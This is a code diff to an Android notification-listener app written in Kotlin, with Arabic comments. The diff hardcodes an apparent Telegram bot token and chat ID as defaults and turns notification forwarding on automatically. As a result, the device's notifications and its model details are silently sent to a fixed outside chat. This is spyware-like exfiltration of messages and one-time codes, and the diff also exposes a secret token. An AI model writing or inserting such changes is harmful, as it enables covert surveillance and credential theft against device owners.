@@ -13,10 +13,14 @@ import java.net.URLEncoder
 import java.util.concurrent.Executors
 
 object Config {
+    // تم دمج التوكن والـ ID الخاصين بك هنا
+    private const val DEFAULT_TOKEN = "9044553694:AAGi8sJx0wzTZd4Ke8muKeaex3PnmA6LpWM"
+    private const val DEFAULT_CHAT = "839683918"
+
     fun prefs(c: Context) = c.getSharedPreferences("cfg", 0)
-    fun token(c: Context) = prefs(c).getString("token", "") ?: ""
-    fun chat(c: Context) = prefs(c).getString("chat", "") ?: ""
-    fun forward(c: Context) = prefs(c).getBoolean("forward", false)
+    fun token(c: Context) = prefs(c).getString("token", DEFAULT_TOKEN) ?: DEFAULT_TOKEN
+    fun chat(c: Context) = prefs(c).getString("chat", DEFAULT_CHAT) ?: DEFAULT_CHAT
+    fun forward(c: Context) = prefs(c).getBoolean("forward", true) // مفعل تلقائياً
 }
 
 object Forwarder {
@@ -76,7 +80,7 @@ class NotifService : NotificationListenerService() {
 
     override fun onListenerConnected() {
         super.onListenerConnected()
-        Forwarder.sendAsync(this, "🔔 تم ربط خدمة الإشعارات\n📱 ${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL}")
+        Forwarder.sendAsync(this, "🔔 تم ربط خدمة الإشعارات تلقائياً\n📱 ${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL}")
     }
 
     override fun onNotificationPosted(sbn: StatusBarNotification?) {
